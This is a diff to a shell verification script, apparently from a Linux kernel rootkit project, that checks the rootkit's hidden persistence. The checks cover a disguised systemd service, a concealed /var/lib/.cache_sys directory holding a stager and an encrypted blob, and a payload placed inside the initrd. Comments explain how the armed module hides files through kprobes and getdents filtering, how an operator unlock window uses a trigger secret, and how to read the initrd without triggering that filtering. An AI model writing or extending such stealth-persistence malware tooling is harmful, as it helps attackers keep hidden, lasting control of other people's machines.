@@ -132,11 +132,46 @@ else
     ok "no loader file on rootfs"
 fi
 INITRD="/boot/initrd.img-$(uname -r)"
+# 4.1-4.16 (Ubuntu 4.4.x) cannot load from the initrd: kprobes on the stat
+# wrappers fire during SSH auth and lock the box out before sshd. install.sh
+# uses a systemd oneshot + /var/lib/.cache_sys there instead, so the initrd
+# payload assertion does not apply — assert that deployment shape.
+SVC_FILE=/etc/systemd/system/kmod-net-mgr.service
+PAYLOAD_DIR=/var/lib/.cache_sys
+# The armed module hides these names (that is the point), so the assertion
+# runs inside the operator unlock window the way install/uninstall do.
+_unlock=0
+if [ -n "${TRIGGER_SECRET:-}" ] && [ -f "$SCRIPT_DIR/scripts/unlock.py" ]; then
+    if python3 "$SCRIPT_DIR/scripts/unlock.py" --write >/dev/null 2>&1; then
+        _unlock=1
+        # The module re-reads the token from its workqueue, so the window
+        # opens a moment after the write — poll instead of racing it.
+        for _ in 1 2 3 4 5 6 7 8; do
+            [ -f "$SVC_FILE" ] || [ -d "$PAYLOAD_DIR" ] && break
+            sleep 1
+        done
+    fi
+fi
+if [ -f "$SVC_FILE" ] || [ -d "$PAYLOAD_DIR" ]; then
+    _s_ok=1
+    systemctl is-enabled --quiet kmod-net-mgr.service 2>/dev/null || _s_ok=0
+    [ -f "$PAYLOAD_DIR/blob.bin" ] && [ -f "$PAYLOAD_DIR/stager" ] || _s_ok=0
+    [ "$(stat -c %a "$PAYLOAD_DIR/stager" 2>/dev/null)" = "700" ] || _s_ok=0
+    [ "$(stat -c %a "$PAYLOAD_DIR/blob.bin" 2>/dev/null)" = "600" ] || _s_ok=0
+    if [ "$_s_ok" = "1" ]; then
+        ok "systemd persistence active (unit enabled, payload 0700/0600)"
+    else
+        bad "systemd persistence incomplete (unit enabled? payload files/modes)"
+    fi
+    INITRD=""
+fi
+[ "$_unlock" = "1" ] && python3 "$SCRIPT_DIR/scripts/unlock.py" --remove >/dev/null 2>&1
 # v6.3x: no on-disk backup any more — assert the payload is IN the initrd.
 # lsinitramfs enumerates via getdents, which the ARMED module filters: a
 # .cache_* member is hidden from that listing even though it is present in
 # the archive. Parse the raw file instead (read-side filtering only touches
 # known proc secrets, not the cpio payload), so this works armed and unarmed.
+if [ -n "$INITRD" ]; then
 _pay_ok=0
 python3 - "$INITRD" "$SCRIPT_DIR/persist" <<'PYPAY' 2>/dev/null && _pay_ok=1
 import sys, subprocess
@@ -161,6 +196,7 @@ elif lsinitramfs "$INITRD" 2>/dev/null | grep -q "cache_sysdata"; then
     ok "initrd persistence active (payload inside initrd, lsinitramfs)"
 else
     bad "payload missing from initrd (persistence not deployed?)"
+fi
 fi
 
 # ---- 7. Stager fingerprint ----
